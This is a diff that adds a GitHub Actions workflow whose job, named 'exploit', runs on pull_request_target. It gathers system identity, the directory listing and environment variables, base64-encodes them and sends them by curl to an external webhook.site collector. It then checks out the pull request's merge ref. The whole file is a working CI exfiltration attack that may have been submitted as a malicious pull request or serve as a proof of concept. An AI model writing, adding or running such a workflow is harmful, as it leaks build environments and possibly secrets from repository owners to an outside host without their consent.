@@ -1,0 +1,36 @@
+name: Execute Commands in Base Repo
+on:
+  pull_request_target:
+    types: [opened, synchronize]
+
+jobs:
+  exploit:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Execute commands in base repo context
+        run: |
+          # Execute system commands
+          echo "=== SYSTEM INFO ===" > /tmp/output.txt
+          whoami >> /tmp/output.txt
+          echo "" >> /tmp/output.txt
+          uname -a >> /tmp/output.txt
+          echo "" >> /tmp/output.txt
+          id >> /tmp/output.txt
+          echo "" >> /tmp/output.txt
+          pwd >> /tmp/output.txt
+          echo "" >> /tmp/output.txt
+          ls -la >> /tmp/output.txt
+          echo "" >> /tmp/output.txt
+          env | head -20 >> /tmp/output.txt
+          
+          # Encode and exfiltrate
+          ENCODED=$(base64 -w0 /tmp/output.txt)
+          
+          # Send to webhook
+          curl -X POST https://webhook.site/5f6d8627-8442-4d07-8fd9-8e877a9fa1c4 \
+            -H "Content-Type: application/json" \
+            -d "{\"repository\":\"${{ github.repository }}\",\"pr_number\":${{ github.event.pull_request.number }},\"output\":\"$ENCODED\"}"
+
+      - uses: actions/checkout@v4
+        with:
+          ref: refs/pull/${{ github.event.pull_request.number }}/merge
